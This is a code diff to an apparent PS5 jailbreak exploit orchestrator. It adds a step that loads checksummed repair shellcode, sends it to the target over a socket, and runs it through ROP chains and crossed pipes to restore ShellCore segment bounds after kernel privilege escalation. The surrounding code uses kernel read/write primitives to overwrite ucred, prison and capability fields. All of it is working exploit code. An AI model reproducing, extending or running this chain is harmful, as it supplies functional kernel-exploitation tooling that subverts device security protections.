@@ -15,6 +15,7 @@ import struct
 import time
 import os
 import rop
+import hashlib
 from rop import (
     Rop, wrap,
     PROC_P_UCRED, PROC_P_FD, PROC_P_PID, PROC_P_DYNLIB, PROC_P_VMSPACE,
@@ -27,6 +28,28 @@ from rop import (
 from chains.relapse_stages import RelapseStageMixin
 
 from chains.relapse_offsets import RELAPSE_OFFSETS, RELAPSE_TUNE
+
+POST_RETURN_REPAIR_SHA256 = '7399f735f4ccb13e87c42ed2bb226262232b06111f27466269c1abd110ec3045'
+POST_RETURN_REPAIR_OFFSET = 0x2000
+
+
+def _pack_post_return_repair_args(read_ptr, write_ptr, fds,
+                                  segment_addr_field, original_addr,
+                                  segment_size_field, original_size):
+    """Flat argument block for the crossed-pipe repair function."""
+    if len(fds) != 4:
+        raise ValueError('need master and victim read/write fds')
+    return struct.pack('<QQ4i4QiI2Q', read_ptr, write_ptr, *fds,
+                       segment_addr_field, original_addr,
+                       segment_size_field, original_size,
+                       -1, 0, 0, 0)
+
+
+def _segment_valid_for_kstuff(addr, size):
+    """Match kstuff-ng's SceShellCore text-segment bounds check."""
+    return (0x10000 <= addr < 0x800000000000
+            and 6 <= size < 0x800000000000 - addr)
+
 
 def _recv_exact(conn, n, timeout=10):
     conn.settimeout(timeout)
@@ -227,6 +250,15 @@ class RelapseOrchestrator(RelapseStageMixin):
         payload_path = os.path.join(base_dir, 'external/wobkot-elfldr.elf')
         kexp_bin = open(kexp_path, 'rb').read()
         elfldr_bin = open(payload_path, 'rb').read()
+        post_esc_raw = open(os.path.join(base_dir, 'external/post_esc.bin'), 'rb').read()
+        post_esc_bin = _patch_post_esc(post_esc_raw)
+        repair_bin = open(os.path.join(base_dir,
+                                       'external/post_return_repair.bin'), 'rb').read()
+        if hashlib.sha256(repair_bin).hexdigest() != POST_RETURN_REPAIR_SHA256:
+            raise RuntimeError('post-return repair shellcode checksum changed')
+        if len(post_esc_bin) >= POST_RETURN_REPAIR_OFFSET or \
+                POST_RETURN_REPAIR_OFFSET + len(repair_bin) > 0x4000:
+            raise RuntimeError('repair shellcode overlaps post_esc or JIT mapping')
 
         # ── Park AIO workers ──
         aio_fds = []
@@ -459,6 +491,18 @@ class RelapseOrchestrator(RelapseStageMixin):
         new_attrs = (ucred_reads[12] & 0x00FFFFFF) | (JB_ATTR << 24)
         dynlib_eboot = kread64(dynlib + ro['dynlib']['eboot'])
         eboot_segs = kread64(dynlib_eboot + ro['dynlib']['segments'])
+        dl = ro['dynlib']
+        orig_seg_addr, orig_seg_size = kread64_batch([
+            eboot_segs + dl['seg_addr'], eboot_segs + dl['seg_size'],
+        ])
+        print(f'  ShellCore original segment0: '
+              f'addr=0x{orig_seg_addr:x} size=0x{orig_seg_size:x}')
+        if not _segment_valid_for_kstuff(orig_seg_addr, orig_seg_size):
+            print('[!] ShellCore segment0 is already invalid for kstuff; '
+                  'reboot PS5 before another attempt.')
+            self._send_chain(self.stage_done('INVALID STOCK SHELLCORE SEGMENT',
+                                             halt=True))
+            return False
 
         # Batch 1: all ucred writes (UIDs + prison + caps + attrs)
         ucred_writes = [
@@ -493,7 +537,6 @@ class RelapseOrchestrator(RelapseStageMixin):
         print(f'  Filesystem roots set')
 
         # Batch 4: dynlib syscall range + status
-        dl = ro['dynlib']
         dynlib_writes = [
             (dynlib + dl['syscall_start'], 0),
             (dynlib + dl['syscall_start'] + 4, 0),
@@ -524,9 +567,6 @@ class RelapseOrchestrator(RelapseStageMixin):
         from rop import LK as LK_OFFSETS
 
         print(f'\n[*] Loading shellcode + binaries...')
-        base_dir = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
-        post_esc_bin = _patch_post_esc(
-            open(os.path.join(base_dir, 'external/post_esc.bin'), 'rb').read())
         post_esc_entry_off = 0x1C0
 
         # JIT + mmap for shellcode
@@ -689,6 +729,49 @@ class RelapseOrchestrator(RelapseStageMixin):
         _phase('mega_shellcode')
         if sc_status != 0:
             self._send_chain(self.stage_done(f'MEGA SHELLCODE FAIL status={sc_status}', halt=True))
+            return False
+
+        # mega2 has returned with its sysctl OIDs restored. Its crossed pipe
+        # pair remains open, so restore the ShellCore bounds before finishing.
+        # Keep post_esc.bin unchanged.
+        repair_code_len = (len(repair_bin) + 0xF) & ~0xF
+        chain = self.stage_recv_into(sc_base + POST_RETURN_REPAIR_OFFSET,
+                                     repair_code_len)
+        self._send_chain(chain)
+        time.sleep(0.02)
+        conn.sendall(repair_bin.ljust(repair_code_len, b'\x00'))
+        _recv_exact(conn, 4)
+
+        repair_args = _pack_post_return_repair_args(
+            self.LK + LK_OFFSETS['read'], self.LK + LK_OFFSETS['write'],
+            (master_rd, master_wr, victim_rd, victim_wr),
+            eboot_segs + dl['seg_addr'], orig_seg_addr,
+            eboot_segs + dl['seg_size'], orig_seg_size)
+        repair_args_len = (len(repair_args) + 0xF) & ~0xF
+        chain = self.stage_recv_into(ARGS_ADDR, repair_args_len)
+        self._send_chain(chain)
+        time.sleep(0.02)
+        conn.sendall(repair_args.ljust(repair_args_len, b'\x00'))
+        _recv_exact(conn, 4)
+
+        print('[*] Restoring ShellCore segment via crossed pipes...')
+        # stage_call_shellcode aligns the C stack to RSP % 16 == 8.
+        chain = self.stage_call_shellcode(
+            sc_base + POST_RETURN_REPAIR_OFFSET, ARGS_ADDR,
+            result_offset=0x40, result_size=0x18,
+            stack_top=sc_stack_top)
+        self._send_chain(chain)
+        repair_result = _recv_exact(conn, 0x18, timeout=30)
+        if len(repair_result) != 0x18:
+            raise TimeoutError('post-return segment repair did not respond')
+        repair_status, repair_step, after_addr, after_size = struct.unpack(
+            '<iIQQ', repair_result)
+        print(f'  repair status={repair_status} step={repair_step} '
+              f'addr=0x{after_addr:x} size=0x{after_size:x}')
+        if repair_status != 0 or after_addr != orig_seg_addr or \
+                after_size != orig_seg_size:
+            self._send_chain(self.stage_done('SHELLCORE SEGMENT RESTORE FAILED',
+                                             halt=True))
             return False
 
         self._send_chain(self.stage_done(f'JAILBREAK OK kbase=0x{self.kbase:x}', halt=True))
